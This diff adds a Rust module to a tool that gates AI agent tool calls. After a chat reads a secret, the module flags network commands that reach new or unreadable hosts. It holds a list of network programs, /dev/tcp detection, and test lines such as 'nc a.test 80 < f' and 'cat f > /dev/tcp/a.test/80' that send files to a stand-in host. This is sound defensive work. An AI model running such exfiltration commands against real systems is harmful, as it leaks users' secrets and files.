@@ -1,0 +1,541 @@
+//! Row 2 of the open mode: after the chat read a secret, a host it has not
+//! reached asks, and so does a network program whose host cannot be read.
+//! Every other taint rule is recorded. A host on this machine never asks.
+//!
+//! The mark is made when a call that reads a secret runs, or is asked about.
+//! Pi's plugin tells the gate what the person answered at Pi's own card
+//! ([`tells_the_answer`]), so there an ask marks on a yes only
+//! ([`answered`]); elsewhere derm does not see the answer and the ask marks.
+//!
+//! The light tier's state file is written on the chat's first call. After
+//! that a file that is missing, empty or cannot be read has lost what it
+//! held, and counts as a secret read; so does a daemon that gives no answer.
+
+use std::path::{Path, PathBuf};
+
+use derm_core::open::shell;
+use derm_core::policy::{decode_escapes, fold_text, permission_of, Action, Step};
+use derm_tap::results::state::{Mark, State};
+use derm_tap::results::verdict::{From, Verdict};
+use derm_tap::results::{fingerprint, hosts};
+
+use super::super::core::{is_shell_tool, GateAnswer, GateCall};
+use super::super::daemon::{self, Env};
+use super::super::open::{reads_a_secret, shell_text, Recorded};
+use super::facts::{self, Facts};
+use super::shell::{local_host, net_values};
+use super::{light_verdict, mark_event, mark_id, review_event, rules, shown, state, Hit, Review};
+use super::{Store, DAEMON_TIER};
+
+/// The harnesses whose plugin records the person's answer to every ask with
+/// the gate (`contracts/gate-serve.md`, `record`).
+pub fn tells_the_answer(harness: &str) -> bool {
+    matches!(harness, "pi" | "oh-my-pi")
+}
+
+/// What one call does that row 2 looks at.
+struct Reach {
+    /// What the other presets' rules read.
+    today: Facts,
+    secret: bool,
+    /// Hosts off this machine.
+    hosts: Vec<String>,
+    /// A network program whose host the line does not show.
+    unread: bool,
+}
+
+impl Reach {
+    fn of(call: &GateCall, normalized: &str, env: &Env, cwd: &Path) -> Reach {
+        let today = facts::of_each(normalized, &call.tool_input, cwd, &env.homes());
+        let mut hosts = today.hosts.clone();
+        let mut unread = false;
+        if is_shell_tool(normalized) {
+            let raw = decode_escapes(&shell_text(normalized, &call.tool_input));
+            let (more, not_shown) = reached(&raw);
+            unread = not_shown;
+            for h in more {
+                if !hosts.contains(&h) {
+                    hosts.push(h);
+                }
+            }
+        }
+        hosts.retain(|h| !local_host(h));
+        Reach {
+            today,
+            secret: reads_a_secret(call, normalized, env),
+            hosts,
+            unread,
+        }
+    }
+
+    fn is_empty(&self) -> bool {
+        self.today.is_empty() && !self.secret && self.hosts.is_empty() && !self.unread
+    }
+}
+
+/// Programs that reach a host their operands name.
+const NET: &[&str] = &[
+    "curl", "wget", "wget2", "aria2c", "http", "https", "httpie", "xh", "lynx", "w3m", "links",
+    "elinks", "nc", "ncat", "netcat", "socat", "telnet", "ftp", "lftp", "tftp", "ssh", "autossh",
+    "scp", "sftp", "rsync", "dig", "nslookup", "host",
+];
+
+/// curl's options that take a value, by the letter as written (curl(1),
+/// 8.5.0): the ones the folded list ([`net_values`]) cannot tell apart.
+const CURL_VALUES: &str = "AbcCdDeEFhHKmoPQrtTuUwxXyYz";
+
+/// The hosts the text's network programs name, and whether one's cannot be
+/// read. Read before the fold: curl's `-K` (a file of URLs) and `-k` differ.
+fn reached(raw: &str) -> (Vec<String>, bool) {
+    let mut found = Vec::new();
+    let mut unread = false;
+    let read = shell::read(raw);
+    // Text derm may split wrongly, with a network program's name in it.
+    if !read.sure {
+        let low = fold_text(raw);
+        unread = low
+            .split(|c: char| !(c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.')))
+            .any(|w| NET.contains(&w) && !matches!(w, "host" | "links" | "http" | "https"));
+    }
+    for text in std::iter::once(raw).chain(read.nested.iter().map(String::as_str)) {
+        for c in derm_core::command::head_commands(text, NET) {
+            let (hosts, dark) = of_command(&c);
+            found.extend(hosts);
+            unread |= dark;
+        }
+        // bash's own network files (bash(1), REDIRECTION).
+        let low = fold_text(text);
+        for net in ["/dev/tcp/", "/dev/udp/"] {
+            for (i, m) in low.match_indices(net) {
+                let host = low[i + m.len()..].split('/').next().unwrap_or("");
+                unread |= !local_host(host);
+            }
+        }
+    }
+    (found, unread)
+}
+
+/// One network command's hosts, and whether it may reach one its words do not
+/// show.
+fn of_command(c: &[String]) -> (Vec<String>, bool) {
+    let head = c[0].as_str();
+    let low: Vec<String> = c.iter().map(|w| fold_text(w)).collect();
+    let mut operands: Vec<&str> = Vec::new();
+    let mut elsewhere = false;
+    let mut k = 1;
+    while k < c.len() {
+        let (w, l) = (c[k].as_str(), low[k].as_str());
+        if !w.starts_with('-') || w == "-" {
+            operands.push(w);
+            k += 1;
+            continue;
+        }
+        let long = l.split('=').next().unwrap_or(l);
+        elsewhere |= match head {
+            "curl" => {
+                long == "--config" || (!w.starts_with("--") && w.contains('K')) || long == "--proto"
+            }
+            "wget" | "wget2" | "aria2c" => {
+                long == "--input-file" || (!w.starts_with("--") && w.contains('i'))
+            }
+            _ => false,
+        };
+        // `--url <url>` and `--url=<url>`.
+        if long == "--url" {
+            match w.split_once('=') {
+                Some((_, v)) => operands.push(v),
+                None => operands.extend(c.get(k + 1).map(String::as_str)),
+            }
+            k += 2 - usize::from(w.contains('='));
+            continue;
+        }
+        let valued = if head == "curl" && !w.starts_with("--") {
+            // The last letter of a bundle takes the next word.
+            w.chars().last().is_some_and(|x| CURL_VALUES.contains(x))
+                && !w[1..w.len() - 1].contains(|x| CURL_VALUES.contains(x))
+        } else {
+            net_values(head).is_some_and(|v| v.contains(&l))
+        };
+        k += if valued && !w.contains('=') { 2 } else { 1 };
+    }
+    // rsync and scp between folders of this machine reach nothing.
+    let dynamic = |w: &str| w.contains(['$', '`']);
+    if matches!(head, "rsync" | "scp") && !operands.iter().any(|w| w.contains(':') || dynamic(w)) {
+        return (Vec::new(), elsewhere);
+    }
+    let mut out = Vec::new();
+    let mut any = false;
+    let mut dark = elsewhere;
+    for w in &operands {
+        let after = w.split_once("://").map_or(*w, |(_, r)| r);
+        let place = after.split(['/', '?', '#']).next().unwrap_or(after);
+        if dynamic(place) {
+            dark = true;
+            continue;
+        }
+        let named = hosts::host_word(w).into_iter().chain(hosts::url_hosts(w));
+        let mut hs: Vec<String> = named.collect();
+        // A name with no dot, as `localhost:8080`: read as a URL's.
+        if hs.is_empty() && !w.contains("://") {
+            hs = hosts::url_hosts(&format!("http://{w}"))
+                .into_iter()
+                .filter(|h| local_host(h))
+                .collect();
+        }
+        any |= !hs.is_empty();
+        out.extend(hs);
+    }
+    (out, dark || !any)
+}
+
+/// The chat's state for one call, and where what the call adds is kept.
+struct Held {
+    st: State,
+    verdict: Verdict,
+    from: From,
+    named: Vec<String>,
+    store: Store,
+    /// The light tier's file held nothing yet: this is the first call, or
+    /// what it held is lost, and it is written now.
+    write: bool,
+}
+
+/// Where the chat's state is, or `None` when the chat keeps none.
+enum Place {
+    Daemon,
+    /// A `derm run` chat whose daemon cannot be asked, and why.
+    Lost(String),
+    File(PathBuf),
+}
+
+fn place(env: &Env, chat: &str, cwd: &Path) -> Option<Place> {
+    if daemon::chat_token(env, cwd).is_some() {
+        return DAEMON_TIER.then_some(Place::Daemon);
+    }
+    if env.get(crate::hook::RUN_CHAT).is_some() || daemon::token_named(env) {
+        return Some(Place::Lost(
+            "the hook has no chat token it can read".to_string(),
+        ));
+    }
+    state::home(env).map(|h| Place::File(state::file_path(&h, chat)))
+}
+
+fn hold(place: Place, env: &Env, chat: &str, cwd: &Path, asked: &[String]) -> Held {
+    let lost = |why: String| Held {
+        st: State::unreadable(),
+        verdict: Verdict::Deny,
+        from: From::Default,
+        named: Vec::new(),
+        store: Store::None(why),
+        write: false,
+    };
+    match place {
+        Place::Lost(why) => lost(why),
+        Place::Daemon => match state::daemon_ask(env, cwd, chat, asked) {
+            Ok(d) => Held {
+                st: d.state,
+                verdict: d.verdict,
+                from: d.from,
+                named: d.named,
+                store: Store::Daemon,
+                write: false,
+            },
+            Err(why) => lost(format!("the daemon gave no answer ({why})")),
+        },
+        Place::File(path) => {
+            let (verdict, from) = light_verdict(state::home(env).as_deref());
+            let empty = is_empty(&path);
+            let gone = empty && has_begun(env, chat);
+            let (st, store) = match state::load(&path) {
+                Ok(_) if gone => (State::unreadable(), Store::File(path)),
+                Ok(s) => (s, Store::File(path)),
+                Err(why) => (State::unreadable(), Store::None(why)),
+            };
+            Held {
+                st,
+                verdict,
+                from,
+                named: Vec::new(),
+                store,
+                write: empty,
+            }
+        }
+    }
+}
+
+/// No state file, or one that holds nothing.
+fn is_empty(path: &Path) -> bool {
+    std::fs::symlink_metadata(path).map_or(true, |m| m.is_file() && m.len() == 0)
+}
+
+/// Whether the light tier's log holds an earlier call of this chat.
+fn has_begun(env: &Env, chat: &str) -> bool {
+    state::home(env).is_some_and(|h| {
+        std::fs::symlink_metadata(super::super::locallog::log_path(&h, chat)).is_ok()
+    })
+}
+
+fn here() -> PathBuf {
+    std::env::current_dir().unwrap_or_else(|_| PathBuf::from("/"))
+}
+
+/// Row 2 for the answer so far; what it only records goes to `recorded`.
+pub fn adjust(answer: GateAnswer, call: &GateCall, env: &Env, recorded: &Recorded) -> GateAnswer {
+    let Some(chat) = call.chat.as_deref().filter(|c| !c.is_empty()) else {
+        return answer;
+    };
+    let cwd = here();
+    let reach = Reach::of(call, &answer.normalized_tool, env, &cwd);
+    let Some(place) = place(env, chat, &cwd) else {
+        return answer;
+    };
+    if reach.is_empty() {
+        // Only the chat's first call leaves something: its state file.
+        if let Place::File(path) = &place {
+            if is_empty(path) && !has_begun(env, chat) {
+                let _ = state::save(path, &State::default());
+            }
+        }
+        return answer;
+    }
+    let held = hold(place, env, chat, &cwd, &reach.today.hosts);
+    let st = &held.st;
+
+    let after_secret = st.unreadable || st.marks.iter().any(|m| m.reason == "secret-read");
+    let new: Vec<String> = reach
+        .hosts
+        .iter()
+        .filter(|h| st.hosts_full || !st.hosts.contains(&fingerprint(h)))
+        .cloned()
+        .collect();
+    let since = if st.unreadable {
+        "with a taint state that could not be read"
+    } else {
+        "after a secret read"
+    };
+    let mut hits: Vec<Hit> = Vec::new();
+    if after_secret && !new.is_empty() {
+        hits.push(Hit {
+            rule: "new-host",
+            why: format!("reaches {} for the first time {since}", shown(&new)),
+            paths: Vec::new(),
+        });
+    } else if after_secret && reach.unread {
+        hits.push(Hit {
+            rule: "new-host",
+            why: format!("reaches a host derm cannot read {since}"),
+            paths: Vec::new(),
+        });
+    }
+    // A deny the person set (`derm run --taint`, the setting) holds for every
+    // rule, as it does beside the other presets.
+    let theirs = held.verdict == Verdict::Deny && !matches!(held.from, From::Default);
+    for h in rules(&reach.today, st, &held.named) {
+        if theirs {
+            hits.push(h);
+        } else if !hits.iter().any(|k| k.rule == h.rule) {
+            recorded.add(&format!("taint: {}", h.why));
+        }
+    }
+
+    let mut out = answer.clone();
+    let mut review = None;
+    if !hits.is_empty() {
+        let raised = match held.verdict {
+            Verdict::Deny if answer.action != Action::Deny => Some(Action::Deny),
+            Verdict::Ask if answer.action == Action::Allow => Some(Action::Ask),
+            _ => None,
+        };
+        let why = hits
+            .iter()
+            .map(|h| h.why.clone())
+            .collect::<Vec<_>>()
+            .join("; ");
+        match raised {
+            Some(a) => {
+                out.action = a;
+                if out.permission.is_none() {
+                    out.permission = hits.iter().find_map(|h| permission_of(Step::Taint(h.rule)));
+                }
+                out.reason = format!(
+                    "taint: {why} (the chat's verdict is {}, {}); {}",
+                    held.verdict.as_str(),
+                    held.from.as_str(),
+                    answer.reason
+                );
+                out.updated_input = None;
+            }
+            None => recorded.add(&format!("taint: {why}")),
+        }
+        if raised.is_some() || (held.verdict == Verdict::Record && answer.action == Action::Allow) {
+            review = Some(Review {
+                hits: &hits,
+                verdict: held.verdict,
+                from: held.from,
+                gave: out.action,
+                marks: st.marks.iter().map(|m| m.id.clone()).collect(),
+            });
+        }
+    }
+
+    let runs = match out.action {
+        Action::Allow => true,
+        // Marked now, where the person's answer is not seen.
+        Action::Ask => !tells_the_answer(&call.harness),
+        Action::Deny => false,
+    };
+    let mut add = State {
+        v: 1,
+        ..State::default()
+    };
+    if runs {
+        add.marks = marks(&reach, call, &out.normalized_tool, st);
+        add.written = reach.today.writes.clone();
+    }
+    if out.action == Action::Allow {
+        add.hosts = reach.hosts.iter().map(|h| fingerprint(h)).collect();
+    }
+    if held.write {
+        // Written even with nothing to add; a lost state stays lost.
+        add.unreadable |= st.unreadable;
+    }
+    let secret = add.marks.iter().any(|m| m.reason == "secret-read");
+    if held.write || !add.is_empty() {
+        if let Err(why) = keep(&held.store, env, &cwd, chat, &add) {
+            // A secret read whose mark cannot be kept is not run: a later
+            // call would not know. Nothing else the state holds asks here.
+            if secret && out.action != Action::Deny {
+                out.action = Action::Deny;
+                out.reason = format!(
+                    "derm's taint state: {why}; a call that reads a secret is not run with its mark unkept (derm fails closed)"
+                );
+                out.updated_input = None;
+            }
+        }
+    }
+    for m in &add.marks {
+        let _ = daemon::post_event_kept(&mark_event(m, chat, &call.harness), env, &cwd);
+    }
+    if let Some(mut r) = review {
+        r.gave = out.action;
+        let _ = daemon::post_event_kept(&review_event(&r, call, chat), env, &cwd);
+    }
+    out
+}
+
+/// The marks the call makes: its secret read, and, for the record, the
+/// untrusted content it brings in.
+fn marks(reach: &Reach, call: &GateCall, tool: &str, st: &State) -> Vec<Mark> {
+    let id = mark_id(&call.harness, call.tool_use_id.as_deref());
+    let mark = |id: String, reason: &str, kind: &str| Mark {
+        id,
+        reason: reason.into(),
+        kind: kind.into(),
+        tool: tool.to_string(),
+        tool_use_id: call.tool_use_id.clone(),
+    };
+    let mut out = Vec::new();
+    if reach.secret {
+        out.push(mark(format!("{id}-secret"), "secret-read", "secret"));
+    }
+    if let Some(s) = reach.today.source.filter(|s| s.reason != "secret-read") {
+        out.push(mark(id, s.reason, s.kind));
+    }
+    out.retain(|m| !st.marks.iter().any(|x| x.id == m.id));
+    // Past the bound a mark is dropped; a secret read already held is enough.
+    out
+}
+
+fn keep(store: &Store, env: &Env, cwd: &Path, chat: &str, add: &State) -> Result<(), String> {
+    match store {
+        Store::Daemon => state::daemon_add(env, cwd, chat, add),
+        Store::File(p) => state::save(p, add),
+        Store::None(why) => Err(format!("no taint state could be read ({why})")),
+    }
+}
+
+/// The person said yes to an ask, or may have: the call runs, so a secret it
+/// reads marks the chat and the hosts it reaches are not new again. Nothing
+/// when the open mode is off.
+pub fn answered(call: &GateCall, env: &Env) {
+    let cwd = here();
+    let Some(chat) = call.chat.as_deref().filter(|c| !c.is_empty()) else {
+        return;
+    };
+    let (policy, _) = super::super::policy::load_for_hook(env, &cwd);
+    if !policy.open {
+        return;
+    }
+    let normalized =
+        derm_core::policy::normalize_tool_name_for(&call.tool, &policy.servers, &call.harness);
+    let reach = Reach::of(call, &normalized, env, &cwd);
+    let Some(place) = place(env, chat, &cwd) else {
+        return;
+    };
+    let held = hold(place, env, chat, &cwd, &[]);
+    let add = State {
+        v: 1,
+        marks: marks(&reach, call, &normalized, &held.st),
+        written: reach.today.writes.clone(),
+        hosts: reach.hosts.iter().map(|h| fingerprint(h)).collect(),
+        unreadable: held.write && held.st.unreadable,
+        ..State::default()
+    };
+    if add.is_empty() {
+        return;
+    }
+    // Lost here, the state is unreadable to the next call too, which then
+    // counts as after a secret read; a daemon's is asked again.
+    let _ = keep(&held.store, env, &cwd, chat, &add);
+    for m in &add.marks {
+        let _ = daemon::post_event_kept(&mark_event(m, chat, &call.harness), env, &cwd);
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn a_network_programs_host_is_read_or_said_to_be_unread() {
+        for (text, host) in [
+            ("curl https://a.test/x", "a.test"),
+            ("curl -H \"X: $T\" a.test", "a.test"),
+            ("echo \"$(curl a.test/$X)\"", "a.test"),
+            ("scp x u@a.test:/y", "a.test"),
+            ("nc a.test 80 < f", "a.test"),
+            ("curl -k https://a.test", "a.test"),
+        ] {
+            let (hosts, dark) = reached(text);
+            assert!(!dark && !hosts.is_empty(), "{text}: {hosts:?}");
+            assert!(hosts.iter().all(|h| h == host), "{text}: {hosts:?}");
+        }
+        for text in [
+            "curl \"$U\"",
+            "curl https://$H/x",
+            "curl -K cfg",
+            "curl -sK cfg https://a.test",
+            "curl --config cfg",
+            "wget -i list",
+            "cat f > /dev/tcp/a.test/80",
+            "echo \"$(curl $U)\"",
+            "ssh \"$H\"",
+            "curl intranet/x",
+            "rsync -a src/ \"$D\"",
+        ] {
+            assert!(reached(text).1, "{text}");
+        }
+        for text in [
+            "curl http://localhost:8080/x",
+            "curl localhost:3000",
+            "curl http://[::1]:9/",
+            "curl -o out http://127.0.0.1/",
+            "rsync -a src/ dist/",
+            "echo x > /dev/tcp/127.0.0.1/80",
+            "ls",
+        ] {
+            let (hosts, dark) = reached(text);
+            assert!(!dark && hosts.iter().all(|h| local_host(h)), "{text}");
+        }
+    }
+}
